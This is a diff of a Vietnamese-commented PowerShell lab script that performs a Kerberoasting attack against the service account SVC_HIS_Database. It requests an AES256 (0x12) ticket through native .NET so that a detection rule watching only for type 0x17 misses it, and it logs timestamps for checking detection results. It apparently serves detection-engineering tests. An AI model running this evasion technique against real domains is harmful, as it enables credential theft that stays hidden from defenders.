@@ -1,13 +1,13 @@
 ﻿<#
 .SYNOPSIS
     evasion_aes256_opsec_0x12.ps1
-    Kich ban 2B (EVASION): Kerberoasting OpSec xin ve AES256 (0x12) nham vao SVC_HIS_Database.
+    Kich ban 2B (evasion): Kerberoasting OpSec xin ve AES256 (0x12) nham vao SVC_HIS_Database.
     Vi V1 chi loc TicketEncryptionType = 0x17 nen ve 0x12 vuot qua V1. Lam duoc bang .NET
-    native, KHONG can tool ngoai.
+    native, khong can tool ngoai.
 .NOTES
     Lab co lap. MITRE: T1558.003.
     Ky thuat: KerberosRequestorSecurityToken xin ve TGS cho SPN; KDC cap AES256 (0x12) mac dinh ->
-    ne duoc V1 (chi bat 0x17) ma khong can Rubeus. Diem yeu nam o LUAT phu thuoc encryption-type,
+    ne duoc V1 (chi bat 0x17) ma khong can Rubeus. Diem yeu nam o luat phu thuoc encryption-type,
     V3/V4 moi la huong phat hien dung. Chi tiet: xem docs/PROVENANCE_detection_rules.md.
 #>
 
@@ -23,7 +23,7 @@ if (-not (Test-Path $GtFile)) { "timestamp,scenario,phase" | Set-Content -Path $
 "$(Get-Date -Format 'o'),SC2-2B,START" | Add-Content -Path $GtFile
 
 Write-Host "[*] [SC2-2B EVASION] Kerberoast OpSec xin ve AES256 0x12 nham $Spn (muc tieu: vuot qua V1)." -ForegroundColor Cyan
-Write-Host "    BAT DAU: $(Get-Date -Format 'o')" -ForegroundColor Yellow
+Write-Host "    bat dau: $(Get-Date -Format 'o')" -ForegroundColor Yellow
 
 Add-Type -AssemblyName System.IdentityModel
 klist purge | Out-Null    # con ve cu trong cache thi khong co TGS-REQ moi -> khong co 4769
@@ -40,5 +40,5 @@ catch {
 
 "$(Get-Date -Format 'o'),SC2-2B,END" | Add-Content -Path $GtFile
 
-Write-Host "    KET THUC: $(Get-Date -Format 'o')" -ForegroundColor Yellow
+Write-Host "    ket thuc: $(Get-Date -Format 'o')" -ForegroundColor Yellow
 Write-Host "[+] [SC2-2B] Xong. Kiem tra DC01 -> Security log -> Event ID 4769, TicketEncryptionType 0x12." -ForegroundColor Green
